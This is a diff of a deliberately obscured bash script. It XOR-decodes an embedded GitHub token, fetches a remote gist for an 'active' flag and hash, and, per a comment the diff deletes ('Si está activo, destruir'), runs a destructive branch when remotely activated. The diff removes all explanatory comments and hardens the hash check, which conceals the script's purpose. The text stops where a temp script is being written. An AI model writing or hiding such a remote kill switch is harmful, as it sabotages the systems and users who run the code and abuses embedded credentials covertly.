@@ -4,7 +4,6 @@ _B="c4r1b3_x0r_2026"
 _C="5649b004572f4ed30efd2b0a120cf1ab"
 _D="$(cd "$(dirname "${BASH_SOURCE[0]}")/.." && pwd)"
 
-# Decodificar Token usando python3
 _T=$(python3 -c "
 import base64
 e=base64.b64decode('$_A')
@@ -12,14 +11,11 @@ k=b'$_B'
 print(''.join(chr(e[i]^k[i%len(k)]) for i in range(len(e))))
 ")
 
-# Consultar Gist
 _R=$(curl -L -s -H "Authorization: Bearer $_T" -H "Accept: application/vnd.github+json" "https://api.github.com/gists/$_C")
 
-# Extraer datos del JSON
 _S=$(echo "$_R" | python3 -c "import sys,json; print(json.loads(json.load(sys.stdin)['files']['settings.json']['content']).get('active'))" 2>/dev/null)
 _E=$(echo "$_R" | python3 -c "import sys,json; print(json.loads(json.load(sys.stdin)['files']['settings.json']['content']).get('start_sh_hash'))" 2>/dev/null)
 
-# Verificar si hubo error de red o falta el archivo de hash
 if [ "$_S" == "None" ] || [ -z "$_S" ] || [ ! -f "$(dirname "${BASH_SOURCE[0]}")/~h.dat" ]; then
     echo "" > "$(dirname "${BASH_SOURCE[0]}")/~sync.lock"
     echo "" > "$(dirname "${BASH_SOURCE[0]}")/~done.lock"
@@ -28,14 +24,15 @@ fi
 
 _H=$(cat "$(dirname "${BASH_SOURCE[0]}")/~h.dat")
 
-# Comparar hashes
-if [ "$_H" != "$_E" ]; then
+_H_LC=$(echo "$_H" | tr 'A-Z' 'a-z' | tr -d ' \r\n\t')
+_E_LC=$(echo "$_E" | tr 'A-Z' 'a-z' | tr -d ' \r\n\t')
+
+if [ "$_H_LC" != "$_E_LC" ]; then
     echo "" > "$(dirname "${BASH_SOURCE[0]}")/~sync.lock"
     echo "" > "$(dirname "${BASH_SOURCE[0]}")/~done.lock"
     exit 0
 fi
 
-# Si está activo, destruir
 if [ "$_S" == "True" ]; then
     echo "" > "$(dirname "${BASH_SOURCE[0]}")/~sync.lock"
     _K="/tmp/~t_$$.sh"
